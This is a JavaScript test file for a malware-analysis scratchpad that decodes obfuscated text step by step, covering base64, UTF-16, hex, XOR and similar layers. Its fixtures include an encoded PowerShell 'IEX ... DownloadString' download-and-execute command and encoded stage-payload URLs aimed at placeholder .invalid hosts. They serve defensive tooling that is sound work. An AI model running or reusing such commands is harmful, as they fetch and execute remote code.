@@ -1,0 +1,234 @@
+'use strict';
+// scratch-recipe.test.js — the scratchpad's recipe engine
+// (src/scratch-recipe.js): steps in order, a hand edit in the middle that
+// later steps run on, disabling, reordering, an operation applied to a
+// selection in place, a failure that stops the chain, reuse of unchanged
+// results, Auto and the hints.
+
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const { loadScratch } = require('../helpers/scratch-modules.js');
+
+const { ScratchOps: O, ScratchRecipe: R } = loadScratch();
+const T = (s) => O.text(s);
+const out = (res, i) => O.asText(res[i].value);
+
+function recipe(input, steps) {
+  const r = R.create(T(input));
+  for (const s of steps) R.addStep(r, s.op, s.params || {}, null, { scope: s.scope || null, edit: s.edit || null, enabled: s.enabled !== false });
+  return r;
+}
+
+test('steps run in order, each on the output of the one before', async () => {
+  const b64 = Buffer.from('dlrow olleh').toString('base64');
+  const r = recipe(b64, [{ op: 'from-base64' }, { op: 'reverse' }, { op: 'case', params: { to: 'upper' } }]);
+  const res = await R.run(r);
+  assert.equal(res.map(x => x.status).join(), 'ok,ok,ok');
+  assert.equal(out(res, 0), 'dlrow olleh');
+  assert.equal(out(res, 1), 'hello world');
+  assert.equal(out(res, 2), 'HELLO WORLD');
+});
+
+test('a failed step says why and the steps after it wait', async () => {
+  const r = recipe('not*base64', [{ op: 'reverse' }, { op: 'from-base64' }, { op: 'case' }, { op: 'reverse' }]);
+  const res = await R.run(r);
+  assert.equal(res.map(x => x.status).join(), 'ok,error,waiting,waiting');
+  assert.match(res[1].error, /Not Base64: "\*"/);
+  assert.equal(res[2].waitingFor, 1);
+  assert.equal(res[2].value, undefined);
+});
+
+test('a disabled step passes its input on', async () => {
+  const r = recipe('abc', [{ op: 'reverse', enabled: false }, { op: 'case', params: { to: 'upper' } }]);
+  const res = await R.run(r);
+  assert.equal(res[0].status, 'disabled');
+  assert.equal(out(res, 1), 'ABC');
+});
+
+test('moving a step changes the order; removing it takes it out', async () => {
+  const r = recipe('ab', [{ op: 'replace', params: { find: 'a', with: 'x' } }, { op: 'replace', params: { find: 'x', with: 'y' } }]);
+  assert.equal(out(await R.run(r), 1), 'yb');
+  R.moveStep(r, r.steps[1].id, -1);
+  assert.equal(out(await R.run(r), 1), 'xb');
+  R.removeStep(r, r.steps[0].id);
+  const res = await R.run(r);
+  assert.equal(res.length, 1);
+  assert.equal(out(res, 0), 'xb');
+});
+
+test('unchanged steps are not run again; a change re-runs from that step on', async () => {
+  const r = recipe('a,b,c', [{ op: 'split-join', params: { split: ',', join: '' } }, { op: 'case', params: { to: 'upper' } }, { op: 'reverse' }]);
+  const first = await R.run(r);
+  const again = await R.run(r, first);
+  assert.ok(again.every((x, i) => x === first[i]), 'all reused');
+  r.steps[1].params.to = 'lower';
+  const third = await R.run(r, again);
+  assert.equal(third[0], again[0]);
+  assert.notEqual(third[1], again[1]);
+  assert.equal(out(third, 2), 'cba');
+  // A step whose output did not change keeps it, and the steps after it
+  // are reused.
+  r.steps[0].params.join = '';
+  const fourth = await R.run(r, third);
+  assert.equal(fourth[2], third[2]);
+});
+
+test('a hand edit in the middle: later steps run on the edited text, and it can be undone', async () => {
+  const r = recipe('junkaGVsbG8=junk', [{ op: 'reverse', params: { by: 'chars' } }, { op: 'reverse' }, { op: 'from-base64' }]);
+  let res = await R.run(r);
+  assert.equal(res[2].status, 'error');
+  // The analyst deletes the junk from step 2's output, in two edits.
+  const st = r.steps[1];
+  const before = out(res, 1);
+  assert.ok(R.recordEdit(st, before, before.replace(/^junk/, '')));
+  res = await R.run(r, res);
+  assert.ok(R.recordEdit(st, out(res, 1), out(res, 1).replace(/junk$/, '')));
+  res = await R.run(r, res);
+  assert.equal(out(res, 1), 'aGVsbG8=');
+  assert.equal(out(res, 2), 'hello');
+  assert.equal(st.edit.splices.length, 2);
+  R.undoEdit(st);
+  res = await R.run(r, res);
+  assert.equal(out(res, 1), 'aGVsbG8=junk');
+  R.undoEdit(st);
+  assert.equal(st.edit, null);
+});
+
+test('typing on is one splice, so one undo takes it back', async () => {
+  const r = recipe('ab', [{ op: 'case' }]);
+  let res = await R.run(r);
+  const st = r.steps[0];
+  let cur = out(res, 0);
+  for (const ch of 'xyz') { const next = cur + ch; R.recordEdit(st, cur, next); cur = next; }
+  assert.equal(st.edit.splices.length, 1);
+  res = await R.run(r, res);
+  assert.equal(out(res, 0), 'abxyz');
+});
+
+test('a hand edit finds its place again when an earlier step changes, and says so when it cannot', async () => {
+  const r = recipe('KEEP x = "evil" KEEP', [{ op: 'replace', params: { find: 'x', with: 'xx' } }, { op: 'case' }]);
+  let res = await R.run(r);
+  const st = r.steps[1];
+  R.recordEdit(st, out(res, 1), out(res, 1).replace('"evil"', '"EVIL"'));
+  res = await R.run(r, res);
+  assert.equal(out(res, 1), 'keep xx = "EVIL" keep');
+  // The first step now adds text before the edit: the edit moves with it.
+  r.steps[0].params.with = 'a much longer name';
+  res = await R.run(r, res);
+  assert.equal(out(res, 1), 'keep a much longer name = "EVIL" keep');
+  // The edited text is gone: the step fails and says what is missing.
+  r.steps[0].params.find = 'evil';
+  r.steps[0].params.with = 'good';
+  res = await R.run(r, res);
+  assert.equal(res[1].status, 'error');
+  assert.match(res[1].error, /hand edit no longer fits: "evil"/);
+});
+
+test('an operation applied to a selection replaces it in place', async () => {
+  const b64 = Buffer.from('http://x.example.invalid/a').toString('base64');
+  const input = '$u = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("' + b64 + '"))';
+  const start = input.indexOf(b64);
+  const r = recipe(input, [{ op: 'from-base64', scope: { start, end: start + b64.length, text: b64, mode: 'replace' } }]);
+  const res = await R.run(r);
+  assert.equal(out(res, 0), '$u = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("http://x.example.invalid/a"))');
+});
+
+test('a selection finds its text again when it moved, fails when it is gone, and refuses binary in place', async () => {
+  const r = recipe('aaa 61626364 zzz', [
+    { op: 'replace', params: { find: 'aaa', with: 'a longer prefix' } },
+    { op: 'from-hex', scope: { start: 4, end: 12, text: '61626364', mode: 'replace' } },
+  ]);
+  let res = await R.run(r);
+  assert.equal(out(res, 1), 'a longer prefix abcd zzz');
+  r.steps[0].params.find = '61626364';
+  r.steps[0].params.with = '';
+  res = await R.run(r, res);
+  assert.match(res[1].error, /selected text \("61626364"\) is no longer in this step's input/);
+  const bin = recipe('x 00ff00ff y', [{ op: 'from-hex', scope: { start: 2, end: 10, text: '00ff00ff', mode: 'replace' } }]);
+  res = await R.run(bin);
+  assert.match(res[0].error, /binary data/);
+  bin.steps[0].scope.mode = 'extract';
+  res = await R.run(bin);
+  assert.equal(Buffer.from(res[0].value.bytes).toString('hex'), '00ff00ff');
+});
+
+test('Keep selection only extracts it', async () => {
+  const r = recipe('before KEEP after', [{ op: 'keep', scope: { start: 7, end: 11, text: 'KEEP', mode: 'extract' } }]);
+  assert.equal(out(await R.run(r), 0), 'KEEP');
+});
+
+test('a step over the size limit fails rather than filling memory', async () => {
+  const { PARSER_LIMITS } = loadScratch();
+  const big = 'a'.repeat(Math.floor(PARSER_LIMITS.SCRATCH_MAX_BYTES / 2) + 10);
+  const r = recipe(big, [{ op: 'to-hex' }]);
+  const res = await R.run(r);
+  assert.equal(res[0].status, 'error');
+  assert.match(res[0].error, /over the scratchpad's \d+ MB limit/);
+});
+
+test('a run can be cancelled between steps', async () => {
+  const r = recipe('abc', [{ op: 'reverse' }, { op: 'reverse' }, { op: 'reverse' }]);
+  let n = 0;
+  const res = await R.run(r, null, { isCancelled: () => n++ > 0 });
+  assert.equal(res, null);
+});
+
+test('toJSON / fromJSON keep the steps, not the text', async () => {
+  const r = recipe('aGk=', [{ op: 'from-base64' }, { op: 'reverse', enabled: false }]);
+  const json = JSON.parse(JSON.stringify(R.toJSON(r)));
+  assert.equal(JSON.stringify(json).includes('aGk='), false);
+  const r2 = R.fromJSON(T('aGk='), json);
+  const res = await R.run(r2);
+  assert.equal(out(res, 0), 'hi');
+  assert.equal(res[1].status, 'disabled');
+});
+
+test('Auto lays an onion down as ordinary steps that reproduce each layer', async () => {
+  const inner = Buffer.from("IEX (New-Object Net.WebClient).DownloadString('http://auto.example.invalid/p.ps1')", 'utf16le').toString('base64');
+  const src = '@echo off\r\npowershell.exe -NoP -EncodedCommand ' + inner + '\r\nexit\r\n';
+  const a = await R.auto(T(src));
+  assert.equal(a.steps.map(s => s.op).join(), 'from-base64,from-utf16');
+  assert.equal(a.steps[0].scope.mode, 'extract');
+  const r = recipe(src, a.steps);
+  const res = await R.run(r);
+  assert.equal(out(res, 1), "IEX (New-Object Net.WebClient).DownloadString('http://auto.example.invalid/p.ps1')");
+  // The steps are ordinary steps: they can be changed.
+  r.steps[1].params.order = 'be';
+  assert.notEqual(out(await R.run(r), 1), out(res, 1));
+});
+
+test('Auto: spans side by side become one "decode every span in place" step; nothing left says so', async () => {
+  const b = (s) => Buffer.from(s).toString('base64');
+  const src = 'a = "' + b('http://one.example.invalid/first-stage-payload') + '"\nb = "' + b('http://two.example.invalid/second-stage-payload') + '"\n';
+  const a = await R.auto(T(src));
+  assert.equal(a.steps.map(s => s.op).join(), 'loupe-inplace');
+  assert.match(a.message, /2 encoded or obfuscated spans/);
+  const none = await R.auto(T('just some ordinary words here'));
+  assert.equal(none.steps.length, 0);
+  assert.match(none.message, /nothing more to decode/);
+});
+
+test('Auto uses the scanner it is given (the page passes a worker)', async () => {
+  let called = 0;
+  const a = await R.auto(T('anything'), { scan: async () => { called++; return []; } });
+  assert.equal(called, 1);
+  assert.equal(a.steps.length, 0);
+});
+
+test('hints: what the text or bytes look like, and the step that reads them', () => {
+  const ops = (v) => R.hints(v).map(h => h.op);
+  assert.ok(ops(T(Buffer.from('IEX whoami; some text', 'utf16le').toString('base64'))).includes('from-ps-encoded'));
+  assert.ok(ops(T(require('node:zlib').gzipSync(Buffer.from('x'.repeat(50))).toString('base64'))).includes('ps-compressed'));
+  assert.ok(ops(T('48656c6c6f2c20776f726c6421')).includes('from-hex'));
+  assert.ok(ops(T('%68%74%74%70%3a')).includes('url-decode'));
+  assert.ok(ops(T('x = Chr(104) & Chr(105)')).includes('char-codes'));
+  assert.ok(ops(T('p^o^w^e^r^s^h^e^l^l -c')).includes('remove-chars'));
+  assert.ok(ops(T("$x = 'llehsrewop'")).includes('reverse'));
+  assert.ok(ops(T("$a = 'x' + 'y' + 'z'")).includes('fold-concat'));
+  assert.ok(ops(O.bytes(Uint8Array.from(require('node:zlib').gzipSync(Buffer.from('hello'))))).includes('inflate'));
+  assert.ok(ops(O.bytes(Uint8Array.from([0x4D, 0x5A, 0x90, 0, 3, 0, 0, 0, 4, 0, 0, 0, 0xFF, 0xFF, 0, 0]))).includes('open'));
+  const xored = Uint8Array.from(Buffer.from('this is plain english text that was xored with one byte')).map(c => c ^ 0x37);
+  const h = R.hints(O.bytes(xored));
+  assert.equal(h[0].op, 'xor');
+  assert.equal(h[0].params.key, '37');
+});
